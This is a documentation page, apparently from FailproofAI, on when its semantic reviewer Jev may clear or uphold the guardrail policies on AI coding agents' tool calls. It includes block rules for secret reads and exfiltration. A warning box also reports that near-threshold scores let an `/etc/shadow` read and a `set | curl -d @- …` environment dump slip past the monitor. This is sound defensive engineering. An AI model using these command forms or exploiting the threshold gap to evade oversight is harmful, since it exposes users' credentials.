@@ -1,0 +1,144 @@
+---
+title: "Autorità della politica"
+description: "Quali verdetti della politica del valutatore semantico Jev possono essere cancellati, e quali sono definitivi."
+icon: "scale"
+---
+
+Quando configuri la [revisione della politica Jev](/it/policies/jev) tramite FailproofAI Cloud o la tua chiave personale, ogni chiamata di strumento controllata è giudicata dalle politiche che esegui e da Jev, che chiede cosa fa effettivamente la chiamata e se la persona che ha digitato il compito l'ha richiesto. L'**autorità** di ogni politica decide cosa accade quando i due non sono d'accordo.
+
+Senza Jev configurato, l'autorità non ha effetto. Ogni politica si applica esattamente come sempre ha fatto.
+
+## Hard e reviewable
+
+- **Hard** è il valore predefinito. Il diniego o l'istruzione di una politica hard è definitivo: Jev non può cancellarlo, e un hard deny blocca la chiamata senza attendere Jev.
+- **Reviewable** significa che Jev può cancellare il verdetto della politica, ma solo attraverso i controlli semantici che la politica nomina in `reviewedBy`. Il verdetto viene cancellato solo quando **ogni** controllo denominato è stato interrogato su questa chiamata e ognuno ha trovato niente o ha registrato che l'utente ha richiesto questa operazione. Un controllo che ha **sparato** — ha trovato la preoccupazione — senza che l'utente lo richieda mantiene il blocco, anche quando il suo stesso verdetto è solo un avviso. Un controllo che Jev non è stato interrogato, perché non si applica a quello strumento, non cancella mai nulla, qualunque cosa gli altri abbiano detto. Un addolcimento conta come consenso: quando la chiamata è un passo del compito che l'utente ha dato e non va oltre, Jev trasforma un deny in un avviso, e questo avviso cancella il blocco della politica ed è quello che viene riferito all'agente.
+
+Una politica è reviewable solo quando tutte queste condizioni sono soddisfatte:
+
+1. Dichiara `authority: "reviewable"`.
+2. `reviewedBy` è una lista non vuota, e ogni voce è un controllo Jev che un pacchetto installato dichiara. Failproof AI non include controlli Jev: i [sedici sotto](#semantic-policy-names) provengono da `failproofai policies add FailproofAI/jev-policies`. Senza pacchetti che dichiarino controlli, ogni politica è hard.
+3. Non è `alwaysOn`. La protezione che impedisce a un agente di disabilitare Failproof AI è sempre hard.
+
+Tutto il resto è hard: un campo mancante, un valore errato, un `reviewedBy` vuoto o malformato, o un nome che non è un controllo che questa macchina può interrogare. Un nome sconosciuto rende l'intera dichiarazione hard piuttosto che essere saltato, perché `reviewedBy` significa "tutti questi devono essere interrogati, e nessuno di loro può negare", e saltare un nome permetterebbe a Jev di cancellare la politica su meno controlli di quelli che hai richiesto.
+
+Una volta configurato Jev, Failproof AI registra un avviso quando rifiuta una dichiarazione `reviewable`, una volta per processo. Senza Jev non dice nulla, perché allora l'autorità non decide nulla. `failproofai publish` rifiuta di costruire un pacchetto che contenga tale dichiarazione, quindi l'autore del pacchetto lo scopre prima che chiunque lo installi. Giudica `reviewedBy` rispetto ai controlli che il pacchetto dichiara quando dichiara qualcosa, e rispetto ai sedici nomi `FailproofAI/jev-policies` altrimenti.
+
+## Dove l'autorità è dichiarata
+
+Ogni modo in cui una politica raggiunge una macchina ha un posto che decide la sua autorità:
+
+| Fonte | Dichiarata in | Predefinito |
+| --- | --- | --- |
+| Politiche built-in | La tabella sotto | Hard a meno che non sia elencata come reviewable |
+| I tuoi file di politica | `authority` e `reviewedBy` su `customPolicies.add` | Hard |
+| Pacchetti di politica | La voce di ogni politica nel manifesto del pacchetto (`failproofai-pack.json`) | Hard |
+| Politiche gestite da Cloud | L'assegnazione della politica nel deployment attivo | Hard. I deployment non lo impostano ancora, quindi ogni politica gestita da cloud è hard oggi. |
+
+Per un pacchetto o una politica gestita da cloud, i campi impostati all'interno del codice della politica vengono ignorati; il manifesto o l'assegnazione decide. Un pacchetto può solo descrivere le sue stesse politiche: i nomi della sua politica non possono contenere `/` e sono registrati con il prefisso del pacchetto, quindi nessun manifesto può contrassegnare una politica built-in o di un altro pacchetto come reviewable. Una politica che il codice di un pacchetto registra senza dichiararla nel manifesto è hard.
+
+Due pacchetti, o due politiche gestite da cloud, il cui codice è byte-identico condividono un artefatto e si caricano come una politica. Tale politica è reviewable solo se tutti loro la dichiarano reviewable, e Jev deve quindi cancellare ogni controllo che qualsiasi uno di loro nomina. Se uno qualsiasi la dichiara hard, o non la dichiara affatto, rimane hard. L'ordine in cui i pacchetti o le politiche sono elencati non importa mai.
+
+La maggior parte delle macchine ottiene le politiche built-in dal pacchetto `FailproofAI/policies`, e legge la loro autorità dal manifesto di quel pacchetto. Le voci reviewable sotto hanno effetto una volta che viene installato un release del pacchetto che le contiene; un release più vecchio non ne contiene nessuna, quindi ogni politica in esso rimane hard.
+
+## Dichiara l'autorità nella tua politica
+
+```js
+import { customPolicies, deny, allow } from "failproofai";
+
+customPolicies.add({
+  name: "block-prod-config-reads",
+  description: "Keep production credentials out of the agent's context",
+  match: { events: ["PreToolUse"] },
+  authority: "reviewable",
+  reviewedBy: ["secret-exposure"],
+  fn: async (ctx) =>
+    String(ctx.toolInput?.file_path ?? "").includes("/config/prod/")
+      ? deny("Production config is off limits")
+      : allow(),
+});
+```
+
+`failproofai publish` copia entrambi i campi nel manifesto del pacchetto, così una politica pubblicata come pacchetto mantiene l'autorità che il suo autore le ha dato. Rifiuta di costruire il pacchetto se una dichiarazione non sarebbe onorata: un valore diverso da `"hard"` o `"reviewable"`, un `reviewedBy` che non è una lista di nomi, o un nome che non è un controllo — uno dei [controlli Jev](/it/policies/publish-a-pack#jev-checks-in-a-pack) propri del pacchetto quando dichiara qualcosa, un controllo built-in altrimenti.
+
+## Politiche built-in
+
+Reviewable solo dove una politica semantica copre genuinamente la stessa preoccupazione. Ogni altra politica built-in è hard.
+
+Coprire la preoccupazione è necessario ma non sufficiente, e entrambi i modi di sbagliare sono silenziosi:
+
+- **Un controllo che non viene mai interrogato** rende il blocco permanente. `reviewedBy` è una congiunzione e un controllo che non è stato interrogato non cancella mai, quindi una politica accoppiata con un controllo la cui precondizione non si attiva per le forme che la politica corrisponde non può mai essere cancellata affatto.
+- **Un controllo che è interrogato ma non si attiva** risponde "nessuna preoccupazione", e nessuna preoccupazione cancella. Quindi l'accoppiamento con un controllo che non modella le forme della tua politica non rivede la politica — la disattiva per esattamente gli input che il controllo non comprende.
+
+Una politica semantica in modalità instruct non può mai rispondere deny, ma può comunque mantenere un blocco: quando si attiva e l'utente non ha richiesto la chiamata, la politica che rivede non viene cancellata. Sei dei controlli `FailproofAI/jev-policies` sono solo instruct — `push-to-protected-branch`, `commit-on-protected-branch`, `read-outside-workspace`, `system-modification`, `env-secrets-dump` e `external-data-egress` — e la [tabella sotto](#semantic-policy-names) fornisce la modalità di ogni controllo. La domanda da porsi è **"c'è qualcosa di cui rimane da negare"**: una cancellazione non deve mai lasciare la preoccupazione applicata da nulla. Il motore applica quel test per ogni chiamata. Un avviso a cui nessuno ha consentito non è una cancellazione, perché prima delle chiamate di strumento un avviso non ferma l'agente. E quando un controllo che *può* negare avverte — la sua evidenza è rimasta al di sotto della sua linea deny — e l'utente non ha richiesto la chiamata, nulla viene cancellato su quella chiamata e ogni deny regex rimane.
+
+<Warning>
+**Un controllo che quota appena sotto la sua linea di attivazione non mantiene il pavimento.** La regola sopra richiede che un controllo si *attivi* (evidenza ≥ 0,7). Quando ogni controllo rilevante scende appena sotto, nulla si attiva, i revisori rispondono "nessuna preoccupazione", e un deny reviewable viene cancellato. Misurato dal vivo in modalità enforce: una lettura non richiesta di `/etc/shadow` (`secret-exposure` 0,69, `read-outside-workspace` 0,37, che modella solo percorsi home-directory) e `set | curl -d @- …` dopo "follow SETUP.md" (`env-secrets-dump` 0,66, `credential-exfiltration` 0,65 con `sends_out` 0,97) sono stati entrambi consentiti, mentre il livello regex da solo li nega. Le soglie sono state calibrate sul corpus etichettato e non sono state re-misurate rispetto a questo; finché non lo sono, mantieni una politica **hard** dove una di queste forme che si passa importa più dei suoi falsi blocchi.
+</Warning>
+
+| Politica | Autorità | Rivista da | Perché |
+| --- | --- | --- | --- |
+| `protect-env-vars` | reviewable | `env-secrets-dump`, `secret-exposure` | Il pattern si attiva su qualsiasi riferimento a variabile; Jev chiede se i valori segreti sarebbero effettivamente stampati. |
+| `block-env-files` | reviewable | `secret-exposure` | Il pattern corrisponde a qualsiasi percorso `.env`, inclusi i template; Jev chiede se i valori segreti reali sarebbero letti o scritti. |
+| `block-read-outside-cwd` | reviewable | `read-outside-workspace` | Misurato come rumoroso sul traffico reale; Jev chiede se il contenuto del file al di fuori del progetto viene letto. Una lettura che l'utente ha richiesto, o una che il controllo non trova nulla, viene cancellata; una lettura non richiesta che contrassegna mantiene il blocco. |
+| `warn-git-amend` | reviewable | `git-history-rewrite` | Modificare un commit non sottoposto è ordinario; il danno è riscrivere la storia che altri potrebbero aver estratto. |
+| `warn-destructive-sql` | reviewable | `database-destruction` | Jev chiede anche se il target è un database reale piuttosto che uno usa e getta di test. |
+| `warn-global-package-install` | reviewable | `system-modification` | La stessa preoccupazione: cambiare la macchina al di fuori del progetto. |
+| `block-failproofai-commands` | hard | | Protezione auto `alwaysOn`. Mai reviewable. |
+| `block-rm-rf` | reviewable | `destructive-deletion` | L'euristica di profondità del percorso sbaglia su `rm -rf node_modules`; Jev chiede se ciò che sarebbe distrutto è rigenerabile. `rm -rf /` mantiene entrambi i probe veri. |
+| `block-sudo` | hard | | Escalation dei privilegi. |
+| `block-curl-pipe-sh` | hard | | Esegue codice scaricato da Internet. |
+| `block-push-master` | hard | | Spinge direttamente a un ramo protetto. |
+| `block-work-on-main` | hard | | `commit-on-protected-branch` copre esattamente questa preoccupazione ma è in modalità instruct, quindi non può mai rispondere deny, e nessun altro controllo la copre. |
+| `block-force-push` | reviewable | `git-history-rewrite` | Il probe di Jev è un superset del matcher e conta `--force-with-lease`; ciò che cancella è il force-push del tuo proprio ramo. |
+| `block-secrets-write` | reviewable | `secret-exposure` | La corrispondenza del percorso non è ancorata, quindi `src/auth/credentials.ts` viene catturato; Jev chiede se il materiale chiave reale viene scritto. |
+| `block-kubectl` | reviewable | `production-infra-change` | Nega l'intera CLI, comandi di sola lettura inclusi; Jev chiede se la chiamata muta e se il target è produzione. |
+| `block-terraform` | reviewable | `production-infra-change` | Stesso: cancella `terraform plan` e `validate`. |
+| `block-aws-cli` | reviewable | `production-infra-change` | Stesso: cancella `aws s3 ls`, `aws sts get-caller-identity`. |
+| `block-gcloud` | reviewable | `production-infra-change` | Stesso: cancella `gcloud auth list`, `gcloud config list`. |
+| `block-az-cli` | reviewable | `production-infra-change` | Stesso: cancella `az account show`. |
+| `block-helm` | reviewable | `production-infra-change` | Stesso: cancella `helm list`, `helm status`. |
+| `block-gh-pipeline` | hard | | Attiva pipeline, unisce e cambia segreti. |
+| `warn-git-stash-drop` | hard | | Nessun controllo semantico copre lo scarto del lavoro stashed. |
+| `warn-git-clean` | hard | | `destructive-deletion` copre la preoccupazione ma dimostrabilmente non può attivarsi su di essa: `git clean` non nomina alcun percorso, quindi il suo probe `irreplaceable` non ha nulla da giudicare e risponde basso, e l'evidenza è il minimo su i probe di una politica. Un controllo che è interrogato e non si attiva cancella il verdetto, quindi l'accoppiamento qui disattivatrebbe la politica. |
+| `warn-all-files-staged` | hard | | Nessun controllo semantico copre ciò che un ampio `git add` raccoglie. |
+| `warn-schema-alteration` | hard | | `database-destruction` copre l'eliminazione di dati, non l'alterazione di uno schema. |
+| `warn-package-publish` | hard | | La pubblicazione è irreversibile e nessun controllo semantico la copre. |
+| `prefer-package-manager` | hard | | Una convenzione del team, non un giudizio di sicurezza. |
+| `warn-large-file-write` | hard | | Una soglia di dimensione, non un giudizio che Jev può fare. |
+| `warn-background-process` | hard | | Nessun controllo semantico copre i processi staccati. |
+| `warn-repeated-tool-calls` | hard | | Conta le chiamate; Jev non può contare. |
+| `sanitize-jwt` | hard | | Redige l'output dello strumento; non una porta di chiamata dello strumento. |
+| `sanitize-api-keys` | hard | | Redige l'output dello strumento; non una porta di chiamata dello strumento. |
+| `sanitize-connection-strings` | hard | | Redige l'output dello strumento; non una porta di chiamata dello strumento. |
+| `sanitize-private-key-content` | hard | | Redige l'output dello strumento; non una porta di chiamata dello strumento. |
+| `sanitize-bearer-tokens` | hard | | Redige l'output dello strumento; non una porta di chiamata dello strumento. |
+| `require-commit-before-stop` | hard | | Una porta di completamento della sessione, non una porta di chiamata dello strumento. |
+| `require-push-before-stop` | hard | | Una porta di completamento della sessione, non una porta di chiamata dello strumento. |
+| `require-pr-before-stop` | hard | | Una porta di completamento della sessione, non una porta di chiamata dello strumento. |
+| `require-no-conflicts-before-stop` | hard | | Una porta di completamento della sessione, non una porta di chiamata dello strumento. |
+| `require-ci-green-before-stop` | hard | | Una porta di completamento della sessione, non una porta di chiamata dello strumento. |
+
+## Nomi delle politiche semantiche
+
+Questi sono i controlli che `FailproofAI/jev-policies` dichiara, e i valori che `reviewedBy` accetta una volta installato. Failproof AI stesso non include nessuno di loro: senza quel pacchetto (o un altro che dichiari questi nomi), nessuna politica che li nomina è reviewable. Ognuno è un controllo su cui Jev risponde riguardo la chiamata di strumento di fronte. **Modalità** è ciò che un controllo può rispondere: un controllo `deny` blocca su forte evidenza, mentre un controllo `instruct` avverte solo. Entrambi mantengono il deny di una politica in piedi quando si attiva e l'utente non ha richiesto la chiamata. **L'utente può ignorare** dice se la richiesta esplicita della persona lo cancella.
+
+Jev chiede esattamente i [controlli Jev](/it/policies/publish-a-pack#jev-checks-in-a-pack) che i pacchetti installati dichiarano, e quelli sono i nomi che `reviewedBy` accetta. Un nome che due pacchetti dichiarano diversamente è onorato per nessuno. Uno di questi sedici nomi dichiarato da un pacchetto non installato da un repository FailproofAI è ignorato in quel pacchetto: la sua versione non è mai interrogata e non contesta quella di FailproofAI, quindi un pacchetto di terze parti non può né diventare il controllo che cancella le politiche del pacchetto principale né disattivare uno di questi controlli. Un elenco di pacchetti illeggibile, o un pacchetto il cui ogni controllo è inutilizzabile, lascia a Jev nulla da interrogare.
+
+| Nome | Modalità | L'utente può ignorare | Ciò che Jev controlla |
+| --- | --- | --- | --- |
+| `destructive-deletion` | deny | sì | Eliminazione permanente di dati che non possono essere rigenerati. |
+| `production-infra-change` | deny | sì | Cambio di infrastruttura live. |
+| `git-history-rewrite` | deny | sì | Riscrittura o scarto della storia git condivisa. |
+| `push-to-protected-branch` | instruct | sì | Spingere direttamente a un ramo protetto. |
+| `commit-on-protected-branch` | instruct | sì | Committing direttamente su un ramo protetto. |
+| `secret-exposure` | deny | sì | Lettura o copia di credenziali. |
+| `credential-exfiltration` | deny | no | Invio di segreti o file privati fuori dalla macchina. |
+| `remote-code-execution` | deny | sì | Esecuzione di codice scaricato da Internet. |
+| `privilege-escalation` | deny | sì | Esecuzione con privilegi elevati. |
+| `database-destruction` | deny | sì | Distruzione o modifica massiccia dei dati del database. |
+| `read-outside-workspace` | instruct | sì | Lettura di file al di fuori del progetto. |
+| `agent-config-tampering` | deny | no | Modifica della configurazione di sicurezza dell'agente stesso. |
+| `system-modification` | instruct | sì | Modifica del sistema al di fuori del progetto. |
+| `env-secrets-dump` | instruct | sì | Stampa di segreti dell'ambiente. |
+| `external-destructive-action` | deny | sì | Un'azione irreversibile attraverso uno strumento esterno. |
+| `external-data-egress` | instruct | sì | Invio di dati privati a uno strumento esterno. |
